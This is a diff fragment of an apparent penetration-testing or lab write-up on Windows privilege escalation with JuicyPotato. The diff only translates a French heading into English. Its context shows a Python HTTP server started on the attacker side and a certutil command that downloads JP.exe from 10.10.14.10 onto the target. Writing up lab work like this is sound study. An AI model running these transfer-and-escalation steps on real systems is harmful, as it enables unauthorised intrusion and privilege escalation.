@@ -182,7 +182,7 @@ To exploit this vulnerability, we will use **JuicyPotato**, a well-known tool to
 python3 -m http.server 8080
 ```
 
-**Transfert des Fichiers vers la Machine Cible** en utilisant `certutil` :
+**Transfer files to the target machine** using `certutil`:
 
 ```powershell
 certutil.exe -f -urlcache -split http://10.10.14.10:8080/JP.exe
